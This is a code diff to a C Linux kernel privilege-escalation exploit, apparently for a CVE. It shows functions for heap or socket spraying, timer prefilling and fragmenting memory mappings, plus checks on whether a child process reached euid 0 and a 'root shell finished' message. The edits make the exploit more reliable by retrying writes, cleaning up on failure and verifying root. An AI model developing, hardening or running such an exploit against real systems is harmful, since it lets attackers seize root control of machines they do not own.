@@ -260,9 +260,19 @@ static int wr(const char *p, const char *s)
 {
     int fd = open(p, O_WRONLY);
     if (fd < 0) return -1;
-    int r = write(fd, s, strlen(s));
+    size_t len = strlen(s), done = 0;
+    while (done < len) {
+        ssize_t r = write(fd, s + done, len - done);
+        if (r <= 0) {
+            if (r < 0 && errno == EINTR)
+                continue;
+            close(fd);
+            return -1;
+        }
+        done += (size_t)r;
+    } 
     close(fd);
-    return r < 0 ? -1 : 0;
+    return 0;
 }
 static void pin(int cpu)
 {
@@ -519,6 +529,7 @@ static int g_prefill_n;
 static void prefill_timers(int n)
 {
     struct sigevent ev;
+    int made = 0;
 
     g_prefill = calloc((size_t)n, sizeof(*g_prefill));
     if (!g_prefill)
@@ -528,26 +539,37 @@ static void prefill_timers(int n)
     for (int i = 0; i < n; i++) {
         if (timer_create(CLOCK_MONOTONIC, &ev, &g_prefill[i]))
             break;
+        made++;
     }
-    g_prefill_n = n;
+    /* 创建失败后只统计真正创建成功的 timer_t，避免后续使用未初始化项。 */
+    g_prefill_n = made;
 }
 
 static int prepare_fragmented_range(void)
 {
     size_t len = (size_t)VMA_COUNT * PAGE;
     int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
-    void *base;
-    if (fd < 0 || ftruncate(fd, PAGE)) return -1;
+    void *base = MAP_FAILED;
+    if (fd < 0 || ftruncate(fd, PAGE))
+        goto fail;
     base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-    if (base == MAP_FAILED) return -1;
+    if (base == MAP_FAILED)
+        goto fail;
     for (unsigned long i = 0; i < VMA_COUNT; i++) {
         void *want = (char *)base + i * PAGE;
         if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
-            return -1;
+            goto fail;
     }
     close(fd);
     g_frag_base = base; g_frag_len = len;
     return 0;
+
+fail:
+    if (base != MAP_FAILED)
+        munmap(base, len);
+    if (fd >= 0)
+        close(fd);
+    return -1;
 }
 
 static int locker_fn(void *x)
@@ -1000,8 +1022,10 @@ static void start_spray_threads(unsigned char *payload)
     atomic_store(&g_cancel, 0);
     g_spray_n = 0;
     per = g_pool_n / SPRAY_THREADS;
-    if (per <= 0)
-        per = 1;
+    if (per <= 0) {
+        logf("[-] spray: socket pool %d smaller than %d threads\n", g_pool_n, SPRAY_THREADS);
+        return;
+    }
     for (int i = 0; i < SPRAY_THREADS; i++) {
         void *m = mmap(NULL, ANON_LEN, PROT_READ | PROT_WRITE,
                        MAP_PRIVATE | MAP_ANONYMOUS | MAP_NORESERVE, -1, 0);
@@ -2453,7 +2477,11 @@ static int cve98260_worker_main(int argc, char **argv)
 
     raw = malloc(48u << 20);
     evs = malloc(sizeof(*evs) * 400000);
-    if (!raw || !evs) return 1;
+    if (!raw || !evs) {
+        free(raw);
+        free(evs);
+        return 1;
+    }
     if (argc > 2 && !strcmp(argv[1], "cpu")) g_cpu = atoi(argv[2]);
 
     if (argv[0] && argv[0][0] == '\0')
@@ -2723,6 +2751,7 @@ static int cve98260_worker_main(int argc, char **argv)
         logf("[!] child wake write failed\n");
     close(go_fd);
 
+    int child_ok = 0;
     {
         struct child_report rep;
         struct pollfd pf = { .fd = st_fd, .events = POLLIN };
@@ -2735,8 +2764,11 @@ static int cve98260_worker_main(int argc, char **argv)
             logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
                    rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
                    rep.ruid, rep.reuid, rep.rsuid);
-            if (rep.setuid_ret != 0 || rep.reuid != 0)
+            if (rep.setuid_ret != 0 || rep.reuid != 0) {
                 logf("[!] child did not reach euid 0\n");
+            } else {
+                child_ok = 1;
+            }
         } else {
             logf("[!] child report missing (n=%zd)\n", rn);
         }
@@ -2745,11 +2777,20 @@ static int cve98260_worker_main(int argc, char **argv)
     {
         int st = 0;
 
-        if (waitpid(C, &st, 0) == C)
+        if (waitpid(C, &st, 0) == C) {
             logf("[+] child exit status=%#x\n", st);
+            if (!WIFEXITED(st) || WEXITSTATUS(st) != 0)
+                child_ok = 0;
+        } else {
+            child_ok = 0;
+        }
     }
     if (g_held)
         park_forever("root shell finished; failed-plant zombies are held");
+    if (!child_ok) {
+        logf("[-] done: uid0 child failed\n");
+        return 1;
+    }
     logf("[+] done\n");
     return 0;
 }
